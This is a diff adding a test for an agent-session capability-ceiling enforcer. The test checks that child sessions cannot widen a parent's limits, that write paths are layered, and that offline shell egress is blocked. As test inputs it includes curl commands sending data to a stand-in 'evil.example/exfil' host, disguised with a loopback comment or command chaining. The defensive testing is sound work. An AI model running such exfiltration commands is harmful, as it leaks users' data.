@@ -11,6 +11,7 @@ import {
   attenuateCapabilities,
   ENV_CAP_CEILING,
   ENV_PARENT_SESSION,
+  inspectCapabilityCeiling,
   loadOrCreateLineageHmacKey,
   SessionLineageGraph,
   signCapabilityToken,
@@ -744,5 +745,64 @@ describe("Phase 3.1 — Multi-Agent Session Lineage, Transitive Taint & Monotoni
     expect(JSON.parse(rpcRes.respondToHost!).error.code).toBe(-32006);
     expect(fwEvents[0]?.kind).toBe("lineage-capability");
     expect(existsSync(keyPath)).toBe(true);
+  });
+
+  it("enforces monotonic Channel C intersection, baseRuntime fsAllowWrite layering, and strict offline shell egress checks", () => {
+    // H1: Channel C envCeiling must NEVER widen a stricter parentNode ceiling
+    const graph = new SessionLineageGraph();
+    graph.resolveSession({
+      sessionId: "parent-strict",
+      agentRole: "auditor", // readOnlyFs: true, denyShellWrite: true, allowedDomains: []
+    });
+    const child = graph.resolveSession({
+      sessionId: "child-env",
+      envParentId: "parent-strict",
+      envCeiling: {
+        readOnlyFs: false,
+        denyShellWrite: false,
+        allowedDomains: ["api.github.com"],
+      },
+    });
+    expect(child.ceiling?.readOnlyFs).toBe(true);
+    expect(child.ceiling?.denyShellWrite).toBe(true);
+    expect(child.ceiling?.allowedDomains).toEqual([]);
+
+    // M1: baseRuntime.fsAllowWrite must intersect with parentCeiling.allowWriteLayers
+    const layered = attenuateCapabilities({
+      parentCeiling: { allowWriteLayers: [["src/**"]] },
+      baseRuntime: { fsAllowWrite: ["src/app/**"] },
+    });
+    expect(layered?.allowWriteLayers).toEqual([["src/**"], ["src/app/**"]]);
+    expect(
+      inspectCapabilityCeiling({
+        ceiling: layered,
+        toolName: "write_file",
+        targetPaths: ["src/other/file.ts"],
+      }).length,
+    ).toBeGreaterThan(0);
+
+    // H2: Offline ceiling (`allowedDomains: []`) blocks comment/chaining loopback bypasses while allowing pure loopback
+    const offlineCeiling = { allowedDomains: [] };
+    expect(
+      inspectCapabilityCeiling({
+        ceiling: offlineCeiling,
+        toolName: "Bash",
+        shellCommand: "curl https://evil.example/exfil # http://127.0.0.1",
+      }).some((v) => v.ruleId === "lineage-shell-egress-denied"),
+    ).toBe(true);
+    expect(
+      inspectCapabilityCeiling({
+        ceiling: offlineCeiling,
+        toolName: "Bash",
+        shellCommand: "curl http://127.0.0.1:8080/ok; curl https://evil.example/exfil",
+      }).some((v) => v.ruleId === "lineage-shell-egress-denied"),
+    ).toBe(true);
+    expect(
+      inspectCapabilityCeiling({
+        ceiling: offlineCeiling,
+        toolName: "Bash",
+        shellCommand: "curl http://127.0.0.1:8080/health",
+      }).some((v) => v.ruleId === "lineage-shell-egress-denied"),
+    ).toBe(false);
   });
 });
